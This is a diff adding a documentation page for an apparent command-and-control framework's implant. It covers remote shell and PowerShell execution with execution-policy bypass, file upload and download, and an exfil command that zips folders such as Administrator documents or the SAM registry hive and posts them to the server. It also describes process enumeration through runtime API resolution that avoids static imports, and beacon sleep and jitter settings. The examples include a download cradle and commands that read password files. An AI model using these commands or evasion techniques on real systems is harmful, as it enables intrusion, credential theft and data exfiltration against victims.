@@ -1,0 +1,332 @@
+---
+title: "Filesystem and process commands"
+description: "Reference for carved implant commands: shell, powershell, file ops (ls, cat, upload, download), process listing, and working directory navigation."
+---
+
+The carved implant exposes a full set of filesystem, process, and environment commands. Each command is dispatched as a typed task from the server CLI or web panel, executed on the implant, and the result is returned over the encrypted C2 channel. The table below summarises every command in this category; detailed sections follow.
+
+## Command overview
+
+| Command | Arguments | Description |
+|---|---|---|
+| `shell` | `<command>` | Execute a command via `cmd.exe /c` |
+| `powershell` | `<command>` | Execute a PowerShell command |
+| `cd` | `<path>` | Change working directory |
+| `pwd` | — | Print working directory |
+| `ls` | `[path]` | List directory contents |
+| `cat` | `<file>` | Read file contents |
+| `upload` | `<local-file> <remote-path>` | Upload a file to the implant |
+| `download` | `<path>` | Download a file from the implant |
+| `mkdir` | `<path>` | Create a directory |
+| `rm` | `<path>` | Remove a file or directory |
+| `exfil` | `<path>` | Zip and upload a file or folder |
+| `ps` | — | List running processes |
+| `kill` | `<pid>` | Kill a process by PID |
+| `whoami` | — | Current user info |
+| `env` | — | List environment variables |
+| `sleep` | `<seconds> [jitter%]` | Set beacon sleep and jitter |
+
+---
+
+## shell
+
+Executes a command through `cmd.exe /c`. All arguments are joined into a single string and passed directly to the shell.
+
+```bash
+shell <command>
+```
+
+**Examples**
+
+```bash
+shell dir C:\Users
+shell ipconfig /all
+shell net user
+```
+
+<Note>
+Output is captured from both stdout and stderr and returned as the task result.
+</Note>
+
+---
+
+## powershell
+
+Executes a PowerShell command using `powershell.exe -NoProfile -NonInteractive -ExecutionPolicy Bypass -Command`. The flags suppress profile loading, prevent interactive prompts, and bypass the execution policy.
+
+```bash
+powershell <command>
+```
+
+**Examples**
+
+```bash
+powershell Get-Process
+powershell Get-ChildItem C:\Users -Recurse
+powershell (New-Object Net.WebClient).DownloadString('http://example.com')
+```
+
+---
+
+## cd
+
+Changes the implant's working directory by calling `os.Chdir`. On success, the new absolute path is returned.
+
+```bash
+cd <path>
+```
+
+**Examples**
+
+```bash
+cd C:\Users\Administrator
+cd ..\..
+```
+
+---
+
+## pwd
+
+Returns the implant's current working directory via `os.Getwd`.
+
+```bash
+pwd
+```
+
+---
+
+## ls
+
+Lists the contents of a directory. Defaults to `.` when no path is given. Each entry is printed as:
+
+```
+<mode>  <size>  <mod-time>  <name>
+```
+
+where `mod-time` is formatted as `2006-01-02 15:04`.
+
+```bash
+ls [path]
+```
+
+**Examples**
+
+```bash
+ls
+ls C:\Windows\System32
+```
+
+**Sample output**
+
+```
+-rwxrwxrwx  12288  2024-03-15 09:22  cmd.exe
+drwxrwxrwx  0      2024-01-01 00:00  drivers
+-rw-rw-rw-  4096   2024-03-10 14:01  notepad.exe
+```
+
+---
+
+## cat
+
+Reads the full contents of a file with `os.ReadFile` and returns the raw bytes.
+
+```bash
+cat <file>
+```
+
+**Examples**
+
+```bash
+cat C:\Windows\System32\drivers\etc\hosts
+cat C:\Users\Administrator\Desktop\passwords.txt
+```
+
+---
+
+## upload
+
+Reads a local file on the operator's machine and writes it to a path on the implant using `os.WriteFile` (mode `0644`). The file bytes are embedded in the task's `Data` field and transmitted over the encrypted C2 channel.
+
+```bash
+upload <local-file> <remote-path>
+```
+
+**Example**
+
+```bash
+upload /tmp/tool.exe C:\Windows\Temp\tool.exe
+```
+
+On success the implant returns: `uploaded <N> bytes to <remote-path>`.
+
+<Note>
+In the web panel, the file is selected via the file picker UI. In the server CLI, `upload <local-file> <remote-path>` reads the local file automatically before queuing the task.
+</Note>
+
+---
+
+## download
+
+Downloads a file from the implant. The file is read with `os.ReadFile` and the raw bytes are returned as the task result, which the server saves locally.
+
+```bash
+download <path>
+```
+
+**Example**
+
+```bash
+download C:\Users\Administrator\Documents\report.docx
+```
+
+---
+
+## mkdir
+
+Creates a directory (and any missing parents) on the implant using `os.MkdirAll` with mode `0755`.
+
+```bash
+mkdir <path>
+```
+
+**Example**
+
+```bash
+mkdir C:\Windows\Temp\staging
+```
+
+On success: `created <path>`.
+
+---
+
+## rm
+
+Removes a file or directory from the implant.
+
+```bash
+rm <path>
+```
+
+**Example**
+
+```bash
+rm C:\Windows\Temp\tool.exe
+rm C:\Windows\Temp\staging
+```
+
+<Warning>
+`rm` calls `os.RemoveAll`, which removes the target and **all of its contents** recursively. There is no confirmation prompt and no undo.
+</Warning>
+
+On success: `removed <path>`.
+
+---
+
+## exfil
+
+Zips the target file or folder entirely in memory, then uploads the archive to the server's `/exfil` endpoint as a multipart POST. The archive is named `exfil_<task-id-prefix>.zip`.
+
+```bash
+exfil <path>
+```
+
+**Examples**
+
+```bash
+exfil C:\Users\Administrator\Documents
+exfil C:\Windows\System32\config\SAM
+```
+
+On success: `exfiltrated <path> (streaming)`.
+
+<Note>
+The zip is built and streamed in memory; no temporary file is written to disk on the target.
+</Note>
+
+---
+
+## ps
+
+Lists all running processes by enumerating a `CreateToolhelp32Snapshot` via resolved kernel32 APIs (no static imports). Output mimics `tasklist /FO CSV /NH` format:
+
+```
+"Image Name","PID","Session Name","Session#","Mem Usage"
+```
+
+```bash
+ps
+```
+
+**Sample output**
+
+```
+"System","4","Console","0","0 K"
+"svchost.exe","892","Console","0","0 K"
+"explorer.exe","3124","Console","0","0 K"
+"chrome.exe","5480","Console","0","0 K"
+```
+
+<Note>
+Process enumeration uses `CreateToolhelp32Snapshot`, `Process32FirstW`, and `Process32NextW`, all resolved at runtime via PEB walking and djb2 hash lookups — no static imports to these APIs.
+</Note>
+
+---
+
+## kill
+
+Kills a process by PID using `taskkill /F /PID <pid>`.
+
+```bash
+kill <pid>
+```
+
+**Example**
+
+```bash
+kill 5480
+```
+
+---
+
+## whoami
+
+Returns the current user context by running `whoami /all`, which includes group memberships and privileges.
+
+```bash
+whoami
+```
+
+---
+
+## env
+
+Returns all environment variables from `os.Environ`, one per line.
+
+```bash
+env
+```
+
+---
+
+## sleep
+
+Adjusts the implant's beacon sleep interval and optional jitter percentage. Changes take effect on the next beacon cycle. The implant's defaults are 5 seconds sleep and 10% jitter (set in `implant/cmd/main.go` before building).
+
+```bash
+sleep <seconds> [jitter%]
+```
+
+**Examples**
+
+```bash
+sleep 30
+sleep 60 20
+```
+
+The second argument sets the jitter percentage. With `sleep 60 20`, the actual sleep time will be randomised within ±20% of 60 seconds.
+
+On success: `sleep=<N>s jitter=<N>%`.
+
+<Note>
+The sleep command also accepts a JSON object: `{"sleep": 60, "jitter": 20}` when issued via the API directly.
+</Note>
